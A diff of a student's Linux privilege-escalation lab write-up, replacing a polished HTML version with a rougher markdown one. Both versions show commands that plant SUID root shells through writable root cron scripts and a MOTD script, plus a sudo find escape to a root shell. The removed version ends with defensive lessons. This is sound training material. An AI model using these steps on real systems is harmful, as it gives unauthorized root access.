@@ -1,14 +1,17 @@
-<HTML><HEAD></HEAD><BODY><!--StartFragment --><html><head></head><body><p>SEC-335 Linux Privilege Escalation Lab: Vulnerability, Discovery &amp; Exploitation Guide</p><h1>SEC-335 Linux Privilege Escalation Lab: Vulnerability, Discovery &amp; Exploitation Guide</h1><h2>Objective</h2><p>The objective of this lab was to enumerate a Linux target, identify potential privilege-escalation vulnerabilities, test the identified vectors, and document the results using terminal screenshots. The investigation covered LinPEAS, SUID binaries, sudo permissions, writable directories and scripts, scheduled root tasks, PATH configuration, and MOTD execution.</p><h2>Lab Environment</h2>
-Item | Value
--- | --
-Target hostname | ws-01
-Target IP | 192.168.3.205
-SSH port | 10001
-Initial user | bthomas
-Initial UID | 1004
-Enumeration tool | LinPEAS
+PHASE 0: Preperations/Checks
+<img width="1347" height="565" alt="image" src="https://github.com/user-attachments/assets/0dc7e721-f1f1-4bfc-abf5-7ea4391ecbc9" />
+This screenshot shows hostname, id, and sudo -l.
 
-<h1>Phase 0: Preparation and Enumeration</h1><h3>Initial Access and Sudo Permissions</h3><p>&lt;img width="1347" height="565" alt="Initial access, hostname, id, and sudo permissions" src="<a href="https://github.com/user-attachments/assets/0dc7e721-f1f1-4bfc-abf5-7ea4391ecbc9">https://github.com/user-attachments/assets/0dc7e721-f1f1-4bfc-abf5-7ea4391ecbc9</a>" /&gt;</p><p>This screenshot shows the target hostname, current user identity, and <code inline="">sudo -l</code> output.</p><h3>LinPEAS Full Output</h3><p><a href="https://github.com/Christopher-Lavalette/SEC-335/blob/main/LinPEAS-ng_Output_Lavalette.txt">View the full LinPEAS output</a></p><p>&lt;img width="1185" height="872" alt="SUID binary enumeration" src="<a href="https://github.com/user-attachments/assets/8969f83c-4d3c-4617-a1ee-6e83176b2b36">https://github.com/user-attachments/assets/8969f83c-4d3c-4617-a1ee-6e83176b2b36</a>" /&gt;</p><p>The SUID search was performed with:</p><pre><code>find / -perm -4000 -type f 2&gt;/dev/null</code></pre><h3>Manual Enumeration</h3><p>&lt;img width="1281" height="885" alt="Manual enumeration of SUID files, writable directories, cron jobs, and PATH" src="<a href="https://github.com/user-attachments/assets/20b24f32-6a28-45bc-bd7d-a8ea6dfdb8af">https://github.com/user-attachments/assets/20b24f32-6a28-45bc-bd7d-a8ea6dfdb8af</a>" /&gt;</p><p>The following commands examined SUID binaries, directory permissions, cron configurations, and the PATH environment variable:</p><pre><code>find / -perm -4000 -type f 2&gt;/dev/null
+
+[LINK to the LinPEAS FULL OUTPUT](https://github.com/Christopher-Lavalette/SEC-335/blob/main/LinPEAS-ng_Output_Lavalette.txt)
+
+<img width="1185" height="872" alt="image" src="https://github.com/user-attachments/assets/8969f83c-4d3c-4617-a1ee-6e83176b2b36" />
+This screenshot shows find /-perm -4000 -type f 2>/dev/null
+
+<img width="1281" height="885" alt="image" src="https://github.com/user-attachments/assets/20b24f32-6a28-45bc-bd7d-a8ea6dfdb8af" />
+This screenshot shows 
+
+find / -perm -4000 -type f 2>/dev/null
 ls -ld /opt/lab/bin
 ls -la /opt/lab/bin
 ls -ld /opt/lab/scripts
@@ -17,61 +20,112 @@ ls -ld /etc/update-motd.d
 cat /etc/cron.d/lab-backup
 cat /etc/cron.d/lab-rotate
 cat /etc/cron.d/lab-agent
-echo "$PATH"</code></pre><p>&lt;img width="1184" height="610" alt="Additional enumeration of PATH configuration, scripts, and tools" src="<a href="https://github.com/user-attachments/assets/2e65567b-4d52-4668-9e7c-fd249dc77527">https://github.com/user-attachments/assets/2e65567b-4d52-4668-9e7c-fd249dc77527</a>" /&gt;</p><p>Additional checks examined the PATH configuration, executable permissions, script contents, and available tools:</p><pre><code>cat /etc/profile.d/lab-path.sh
+echo "$PATH"
+
+
+<img width="1184" height="610" alt="image" src="https://github.com/user-attachments/assets/2e65567b-4d52-4668-9e7c-fd249dc77527" />
+
+
+
+cat /etc/profile.d/lab-path.sh
 ls -l /opt/lab/bin/agent
 ls -l /opt/lab/bin/python3
 cat /opt/lab/bin/backup.sh
 cat /opt/lab/scripts/rotate.sh
-ls -la /opt/lab/tools</code></pre><h1>Phase 1: Writable Directory and Root Cron Job</h1><h3>Discovery</h3><p>&lt;img width="926" height="380" alt="Backup cron configuration and script permissions" src="<a href="https://github.com/user-attachments/assets/5e40714a-f135-48d0-af8c-3f10b56939a9">https://github.com/user-attachments/assets/5e40714a-f135-48d0-af8c-3f10b56939a9</a>" /&gt;</p><p>The following commands inspected the backup cron job, directory permissions, and original script:</p><pre><code>cat /etc/cron.d/lab-backup
-ls -ld /opt/lab/bin
-cat /opt/lab/bin/backup.sh</code></pre><p>The script was scheduled to run as root, making its permissions important to the investigation.</p><h3>Script Modification</h3><p>The following script was used during the test:</p><pre><code>cat &gt; /opt/lab/bin/backup.sh &lt;&lt;'EOF'
-#!/bin/bash
-cp /bin/bash /tmp/rootshell
-chmod u+s /tmp/rootshell
-echo "[V1] Backup cron payload executed"
-EOF
-chmod +x /opt/lab/bin/backup.sh
-cat /opt/lab/bin/backup.sh</code></pre><p>&lt;img width="1649" height="677" alt="Backup script modification before waiting for cron execution" src="<a href="https://github.com/user-attachments/assets/2d3d4d5c-65b2-4f9f-81a4-2832517fc7e7">https://github.com/user-attachments/assets/2d3d4d5c-65b2-4f9f-81a4-2832517fc7e7</a>" /&gt;</p><p>The shorter script-writing commands were also entered:</p><pre><code>echo '#!/bin/bash' &gt; /opt/lab/bin/backup.sh
-echo 'cp /bin/bash /tmp/rootshell; chmod u+s /tmp/rootshell' &gt;&gt; /opt/lab/bin/backup.sh</code></pre><h3>Verification</h3><p>&lt;img width="1596" height="828" alt="V1 verification showing network listeners, hostname, and root effective identity" src="<a href="https://github.com/user-attachments/assets/8e15f197-a5ca-4d21-9849-7f43dcbe1702">https://github.com/user-attachments/assets/8e15f197-a5ca-4d21-9849-7f43dcbe1702</a>" /&gt;</p><p>After waiting for the scheduled task, the resulting shell was tested. The screenshot shows root effective privileges.</p><h1>Phase 2: Sudo NOPASSWD Wildcard Using find</h1><p>&lt;img width="1306" height="588" alt="Sudo find command and root identity verification" src="<a href="https://github.com/user-attachments/assets/867eb97b-2bf3-45ac-86fb-ab6dadb38e4b">https://github.com/user-attachments/assets/867eb97b-2bf3-45ac-86fb-ab6dadb38e4b</a>" /&gt;</p><p>The following command tested the sudo rule involving <code inline="">find</code>:</p><pre><code>sudo find /opt/lab/tools/ -exec /bin/bash -p \;</code></pre><p>The <code inline="">hostname</code> and <code inline="">id</code> commands were then used to verify the target and resulting identity.</p><h1>Phase 3: World-Writable Cron Script</h1><h3>Script Modification</h3><p>&lt;img width="1590" height="590" alt="V3 rotation script modification before waiting for cron execution" src="<a href="https://github.com/user-attachments/assets/9bdfc31e-f4fd-4f2f-9091-cbd9398c0aaa">https://github.com/user-attachments/assets/9bdfc31e-f4fd-4f2f-9091-cbd9398c0aaa</a>" /&gt;</p><p>The rotation script was modified during the test:</p><pre><code>echo '#!/bin/bash' &gt; /opt/lab/scripts/rotate.sh
-echo 'cp /bin/bash /tmp/rootshell; chmod u+s /tmp/rootshell' &gt;&gt; /opt/lab/scripts/rotate.sh</code></pre><h3>Verification</h3><p>&lt;img width="1601" height="779" alt="V3 post-wait privilege-escalation verification" src="<a href="https://github.com/user-attachments/assets/74d110b5-e5d7-4267-84f0-b75a2f8d69ce">https://github.com/user-attachments/assets/74d110b5-e5d7-4267-84f0-b75a2f8d69ce</a>" /&gt;</p><p>This screenshot documents the observed result after waiting for the scheduled task.</p><h1>Phase 4: Missing Agent Binary</h1><h3>Initial Investigation</h3><p>&lt;img width="1607" height="511" alt="V4 missing agent binary investigation and preparation" src="<a href="https://github.com/user-attachments/assets/d6e06841-4324-422e-af68-50bc2de31645">https://github.com/user-attachments/assets/d6e06841-4324-422e-af68-50bc2de31645</a>" /&gt;</p><p>Enumeration identified a root-scheduled task referencing <code inline="">/opt/lab/bin/agent</code>, which was initially absent.</p><h3>Post-Wait Verification</h3><p>&lt;img width="1662" height="650" alt="V4 post-wait verification of the agent binary vector" src="<a href="https://github.com/user-attachments/assets/ff0de7dd-1c0f-46b0-bb84-2b1f4ed7f612">https://github.com/user-attachments/assets/ff0de7dd-1c0f-46b0-bb84-2b1f4ed7f612</a>" /&gt;</p><p>This screenshot documents the observed result after the scheduled task had time to run.</p><h1>Phase 5: PATH Hijacking</h1><p>&lt;img width="1252" height="780" alt="V5 PATH hijacking investigation and testing" src="<a href="https://github.com/user-attachments/assets/5b7a5fb8-9bf9-434b-902a-f8a92b61a81b">https://github.com/user-attachments/assets/5b7a5fb8-9bf9-434b-902a-f8a92b61a81b</a>" /&gt;</p><p>The investigation examined the PATH configuration, which placed <code inline="">/opt/lab/bin</code> first. Privileged scripts that rely on PATH rather than absolute executable paths can be vulnerable if untrusted directories are searched.</p><p>The screenshot documents the test performed for this vector.</p><h1>Phase 6: World-Writable MOTD Directory</h1><h3>Script Preparation</h3><p>&lt;img width="1524" height="543" alt="V6 MOTD payload preparation before disconnecting" src="<a href="https://github.com/user-attachments/assets/ff69ccbf-babc-47a6-a247-45f326e1f32b">https://github.com/user-attachments/assets/ff69ccbf-babc-47a6-a247-45f326e1f32b</a>" /&gt;</p><p>The following script was prepared to test execution during a subsequent SSH login:</p><pre><code>cat &gt; /etc/update-motd.d/99-lab-pwn &lt;&lt;'EOF'
-#!/bin/bash
-cp /bin/bash /tmp/rootshell
-chmod u+s /tmp/rootshell
-echo "[V6] MOTD payload executed"
-EOF
-chmod +x /etc/update-motd.d/99-lab-pwn
-cat /etc/update-motd.d/99-lab-pwn</code></pre><p>The SSH session was disconnected and re-established to test the login behavior.</p><h3>Login Verification</h3><p>&lt;img width="922" height="839" alt="V6 MOTD payload executed during SSH login" src="<a href="https://github.com/user-attachments/assets/4d4e6568-e32f-4a3a-877c-6bcbab1b0b30">https://github.com/user-attachments/assets/4d4e6568-e32f-4a3a-877c-6bcbab1b0b30</a>" /&gt;</p><p>The login output contains the marker:</p><pre><code>[V6] MOTD payload executed</code></pre><p>&lt;img width="971" height="437" alt="V6 root effective identity and target hostname verification" src="<a href="https://github.com/user-attachments/assets/51443d7e-deef-4ea7-b57f-d4eec3ec55dd">https://github.com/user-attachments/assets/51443d7e-deef-4ea7-b57f-d4eec3ec55dd</a>" /&gt;</p><p>The verification output shows the hostname and <code inline="">euid=0(root)</code>. The real UID remained <code inline="">bthomas</code>, while the effective UID was root.</p><h1>Phase 7: SUID Python</h1><p>&lt;img width="1452" height="922" alt="V7 SUID Python one-line test" src="<a href="https://github.com/user-attachments/assets/42dd7662-36b2-440d-81f8-ac826d8ebaf7">https://github.com/user-attachments/assets/42dd7662-36b2-440d-81f8-ac826d8ebaf7</a>" /&gt;</p><p>The SUID Python executable identified during enumeration was tested as a potential privilege-escalation vector. The one-liner shown in the screenshot attempted to change the process identity to root and launch a privileged shell.</p><p>The identity and hostname were checked with:</p><pre><code>hostname
-id</code></pre><p>Successful execution of both identity changes should show <code inline="">uid=0(root)</code> and <code inline="">gid=0(root)</code>. The actual command output determines whether the test succeeded.</p><h1>Security Findings and Lessons Learned</h1><p>The lab investigated several Linux configuration weaknesses:</p><ol><li><p><strong>Writable directories:</strong> Privileged tasks can become vulnerable when scripts or executables are stored in user-writable locations.</p></li><li><p><strong>Cron jobs:</strong> Root-scheduled scripts must not be modifiable by unprivileged users.</p></li><li><p><strong>Sudo rules:</strong> Wildcard permissions require careful review when the permitted command can execute other programs.</p></li><li><p><strong>Missing executables:</strong> Privileged scheduled tasks should not reference executable paths that unprivileged users can create or replace.</p></li><li><p><strong>PATH configuration:</strong> Privileged scripts should use trusted executable paths.</p></li><li><p><strong>MOTD scripts:</strong> Login-time scripts must be protected from unauthorized modification.</p></li><li><p><strong>SUID binaries:</strong> SUID executables, especially interpreters and programs that can launch subprocesses, require careful auditing.</p></li></ol><h1>Conclusion</h1><p>This lab combined automated enumeration with manual inspection to investigate potential Linux privilege-escalation paths. The tests covered cron jobs, sudo permissions, writable directories, PATH configuration, MOTD scripts, and a SUID Python executable.</p><p>The LinPEAS report and terminal screenshots document the investigation. Each vector should be reported according to the results actually shown by the evidence, distinguishing a potential vulnerability from a verified privilege escalation.</p></body></html><!--EndFragment --></BODY></HTML>SEC-335 Linux Privilege Escalation Lab: Vulnerability, Discovery & Exploitation GuideSEC-335 Linux Privilege Escalation Lab: Vulnerability, Discovery & Exploitation GuideObjectiveThe objective of this lab was to enumerate a Linux target, identify potential privilege-escalation vulnerabilities, test the identified vectors, and document the results using terminal screenshots. The investigation covered LinPEAS, SUID binaries, sudo permissions, writable directories and scripts, scheduled root tasks, PATH configuration, and MOTD execution.Lab EnvironmentItemValueTarget hostnamews-01Target IP192.168.3.205SSH port10001Initial userbthomasInitial UID1004Enumeration toolLinPEASPhase 0: Preparation and EnumerationInitial Access and Sudo Permissions<img width="1347" height="565" alt="Initial access, hostname, id, and sudo permissions" src="https://github.com/user-attachments/assets/0dc7e721-f1f1-4bfc-abf5-7ea4391ecbc9" />This screenshot shows the target hostname, current user identity, and sudo -l output.LinPEAS Full Output[View the full LinPEAS output](https://github.com/Christopher-Lavalette/SEC-335/blob/main/LinPEAS-ng_Output_Lavalette.txt)<img width="1185" height="872" alt="SUID binary enumeration" src="https://github.com/user-attachments/assets/8969f83c-4d3c-4617-a1ee-6e83176b2b36" />The SUID search was performed with:find / -perm -4000 -type f 2>/dev/nullManual Enumeration<img width="1281" height="885" alt="Manual enumeration of SUID files, writable directories, cron jobs, and PATH" src="https://github.com/user-attachments/assets/20b24f32-6a28-45bc-bd7d-a8ea6dfdb8af" />The following commands examined SUID binaries, directory permissions, cron configurations, and the PATH environment variable:find / -perm -4000 -type f 2>/dev/null
-ls -ld /opt/lab/bin
-ls -la /opt/lab/bin
-ls -ld /opt/lab/scripts
-ls -la /opt/lab/scripts
-ls -ld /etc/update-motd.d
+ls -la /opt/lab/tools
+
+PHASE 1: Writeable directory and root cron
+
+<img width="926" height="380" alt="image" src="https://github.com/user-attachments/assets/5e40714a-f135-48d0-af8c-3f10b56939a9" />
 cat /etc/cron.d/lab-backup
-cat /etc/cron.d/lab-rotate
-cat /etc/cron.d/lab-agent
-echo "$PATH"<img width="1184" height="610" alt="Additional enumeration of PATH configuration, scripts, and tools" src="https://github.com/user-attachments/assets/2e65567b-4d52-4668-9e7c-fd249dc77527" />Additional checks examined the PATH configuration, executable permissions, script contents, and available tools:cat /etc/profile.d/lab-path.sh
-ls -l /opt/lab/bin/agent
-ls -l /opt/lab/bin/python3
-cat /opt/lab/bin/backup.sh
-cat /opt/lab/scripts/rotate.sh
-ls -la /opt/lab/toolsPhase 1: Writable Directory and Root Cron JobDiscovery<img width="926" height="380" alt="Backup cron configuration and script permissions" src="https://github.com/user-attachments/assets/5e40714a-f135-48d0-af8c-3f10b56939a9" />The following commands inspected the backup cron job, directory permissions, and original script:cat /etc/cron.d/lab-backup
 ls -ld /opt/lab/bin
-cat /opt/lab/bin/backup.shThe script was scheduled to run as root, making its permissions important to the investigation.Script ModificationThe following script was used during the test:cat > /opt/lab/bin/backup.sh <<'EOF'
+cat /opt/lab/bin/backup.sh
+
+REPLACE IT
+
+cat > /opt/lab/bin/backup.sh <<'EOF'
 #!/bin/bash
 cp /bin/bash /tmp/rootshell
 chmod u+s /tmp/rootshell
 echo "[V1] Backup cron payload executed"
 EOF
 chmod +x /opt/lab/bin/backup.sh
-cat /opt/lab/bin/backup.sh<img width="1649" height="677" alt="Backup script modification before waiting for cron execution" src="https://github.com/user-attachments/assets/2d3d4d5c-65b2-4f9f-81a4-2832517fc7e7" />The shorter script-writing commands were also entered:echo '#!/bin/bash' > /opt/lab/bin/backup.sh
-echo 'cp /bin/bash /tmp/rootshell; chmod u+s /tmp/rootshell' >> /opt/lab/bin/backup.shVerification<img width="1596" height="828" alt="V1 verification showing network listeners, hostname, and root effective identity" src="https://github.com/user-attachments/assets/8e15f197-a5ca-4d21-9849-7f43dcbe1702" />After waiting for the scheduled task, the resulting shell was tested. The screenshot shows root effective privileges.Phase 2: Sudo NOPASSWD Wildcard Using find<img width="1306" height="588" alt="Sudo find command and root identity verification" src="https://github.com/user-attachments/assets/867eb97b-2bf3-45ac-86fb-ab6dadb38e4b" />The following command tested the sudo rule involving find:sudo find /opt/lab/tools/ -exec /bin/bash -p \;The hostname and id commands were then used to verify the target and resulting identity.Phase 3: World-Writable Cron ScriptScript Modification<img width="1590" height="590" alt="V3 rotation script modification before waiting for cron execution" src="https://github.com/user-attachments/assets/9bdfc31e-f4fd-4f2f-9091-cbd9398c0aaa" />The rotation script was modified during the test:echo '#!/bin/bash' > /opt/lab/scripts/rotate.sh
-echo 'cp /bin/bash /tmp/rootshell; chmod u+s /tmp/rootshell' >> /opt/lab/scripts/rotate.shVerification<img width="1601" height="779" alt="V3 post-wait privilege-escalation verification" src="https://github.com/user-attachments/assets/74d110b5-e5d7-4267-84f0-b75a2f8d69ce" />This screenshot documents the observed result after waiting for the scheduled task.Phase 4: Missing Agent BinaryInitial Investigation<img width="1607" height="511" alt="V4 missing agent binary investigation and preparation" src="https://github.com/user-attachments/assets/d6e06841-4324-422e-af68-50bc2de31645" />Enumeration identified a root-scheduled task referencing /opt/lab/bin/agent, which was initially absent.Post-Wait Verification<img width="1662" height="650" alt="V4 post-wait verification of the agent binary vector" src="https://github.com/user-attachments/assets/ff0de7dd-1c0f-46b0-bb84-2b1f4ed7f612" />This screenshot documents the observed result after the scheduled task had time to run.Phase 5: PATH Hijacking<img width="1252" height="780" alt="V5 PATH hijacking investigation and testing" src="https://github.com/user-attachments/assets/5b7a5fb8-9bf9-434b-902a-f8a92b61a81b" />The investigation examined the PATH configuration, which placed /opt/lab/bin first. Privileged scripts that rely on PATH rather than absolute executable paths can be vulnerable if untrusted directories are searched.The screenshot documents the test performed for this vector.Phase 6: World-Writable MOTD DirectoryScript Preparation<img width="1524" height="543" alt="V6 MOTD payload preparation before disconnecting" src="https://github.com/user-attachments/assets/ff69ccbf-babc-47a6-a247-45f326e1f32b" />The following script was prepared to test execution during a subsequent SSH login:cat > /etc/update-motd.d/99-lab-pwn <<'EOF'
+cat /opt/lab/bin/backup.sh
+
+
+Before waiting 5 min:
+
+<img width="1649" height="677" alt="image" src="https://github.com/user-attachments/assets/2d3d4d5c-65b2-4f9f-81a4-2832517fc7e7" />
+
+
+
+echo '#!/bin/bash' > /opt/lab/bin/backup.sh
+echo 'cp /bin/bash /tmp/rootshell; chmod u+s /tmp/rootshell' >> /opt/lab/bin/backup.sh
+
+
+
+After 5+ minutes:
+
+<img width="1596" height="828" alt="image" src="https://github.com/user-attachments/assets/8e15f197-a5ca-4d21-9849-7f43dcbe1702" />
+
+After running the commands, it shows uid=0(root) in the final line. 
+
+
+PHASE 2: Sudo NOPASSWD wildcard (find)
+<img width="1306" height="588" alt="image" src="https://github.com/user-attachments/assets/867eb97b-2bf3-45ac-86fb-ab6dadb38e4b" />
+This screenshot shows running sudo find /opt/lab/tools/ -exec /bin/bash -p \;
+this brings to root where I ran hostname and id.
+
+PHASE 3: World-writable cron script
+
+Before waiting 5 min:
+
+<img width="1590" height="590" alt="image" src="https://github.com/user-attachments/assets/9bdfc31e-f4fd-4f2f-9091-cbd9398c0aaa" />
+screenshot shows the echo '#!/bin/bash' > /opt/lab/scripts/rotate.sh
+echo 'cp /bin/bash /tmp/rootshell; chmod u+s /tmp/rootshell' >> /opt/lab/scripts/rotate.sh
+commands.
+
+
+After waiting 5 min:
+
+<img width="1601" height="779" alt="image" src="https://github.com/user-attachments/assets/74d110b5-e5d7-4267-84f0-b75a2f8d69ce" />
+
+
+PHASE 4: Missing Agent/Binary
+Before the Wait
+<img width="1607" height="511" alt="image" src="https://github.com/user-attachments/assets/d6e06841-4324-422e-af68-50bc2de31645" />
+
+
+After the wait:
+<img width="1662" height="650" alt="image" src="https://github.com/user-attachments/assets/ff0de7dd-1c0f-46b0-bb84-2b1f4ed7f612" />
+
+PHASE 5: Path hijack
+<img width="1252" height="780" alt="image" src="https://github.com/user-attachments/assets/5b7a5fb8-9bf9-434b-902a-f8a92b61a81b" />
+
+PHASE 6: World-writable MOTD directory
+Before Disconnect:
+
+<img width="1524" height="543" alt="image" src="https://github.com/user-attachments/assets/ff69ccbf-babc-47a6-a247-45f326e1f32b" />
+
+cat > /etc/update-motd.d/99-lab-pwn <<'EOF'
 #!/bin/bash
 cp /bin/bash /tmp/rootshell
 chmod u+s /tmp/rootshell
 echo "[V6] MOTD payload executed"
 EOF
 chmod +x /etc/update-motd.d/99-lab-pwn
-cat /etc/update-motd.d/99-lab-pwnThe SSH session was disconnected and re-established to test the login behavior.Login Verification<img width="922" height="839" alt="V6 MOTD payload executed during SSH login" src="https://github.com/user-attachments/assets/4d4e6568-e32f-4a3a-877c-6bcbab1b0b30" />The login output contains the marker:[V6] MOTD payload executed<img width="971" height="437" alt="V6 root effective identity and target hostname verification" src="https://github.com/user-attachments/assets/51443d7e-deef-4ea7-b57f-d4eec3ec55dd" />The verification output shows the hostname and euid=0(root). The real UID remained bthomas, while the effective UID was root.Phase 7: SUID Python<img width="1452" height="922" alt="V7 SUID Python one-line test" src="https://github.com/user-attachments/assets/42dd7662-36b2-440d-81f8-ac826d8ebaf7" />The SUID Python executable identified during enumeration was tested as a potential privilege-escalation vector. The one-liner shown in the screenshot attempted to change the process identity to root and launch a privileged shell.The identity and hostname were checked with:hostname
-idSuccessful execution of both identity changes should show uid=0(root) and gid=0(root). The actual command output determines whether the test succeeded.Security Findings and Lessons LearnedThe lab investigated several Linux configuration weaknesses:Writable directories: Privileged tasks can become vulnerable when scripts or executables are stored in user-writable locations.Cron jobs: Root-scheduled scripts must not be modifiable by unprivileged users.Sudo rules: Wildcard permissions require careful review when the permitted command can execute other programs.Missing executables: Privileged scheduled tasks should not reference executable paths that unprivileged users can create or replace.PATH configuration: Privileged scripts should use trusted executable paths.MOTD scripts: Login-time scripts must be protected from unauthorized modification.SUID binaries: SUID executables, especially interpreters and programs that can launch subprocesses, require careful auditing.ConclusionThis lab combined automated enumeration with manual inspection to investigate potential Linux privilege-escalation paths. The tests covered cron jobs, sudo permissions, writable directories, PATH configuration, MOTD scripts, and a SUID Python executable.The LinPEAS report and terminal screenshots document the investigation. Each vector should be reported according to the results actually shown by the evidence, distinguishing a potential vulnerability from a verified privilege escalation.
+cat /etc/update-motd.d/99-lab-pwn
+
+After Reconnect:
+<img width="922" height="839" alt="image" src="https://github.com/user-attachments/assets/4d4e6568-e32f-4a3a-877c-6bcbab1b0b30" />
+This screenshot shows the scruipt executed
+
+<img width="971" height="437" alt="image" src="https://github.com/user-attachments/assets/51443d7e-deef-4ea7-b57f-d4eec3ec55dd" />
+This shows id and hostname
+
+
+PHASE 7: SUID Python
+<img width="1452" height="922" alt="image" src="https://github.com/user-attachments/assets/42dd7662-36b2-440d-81f8-ac826d8ebaf7" />
+Python One liner
+
+
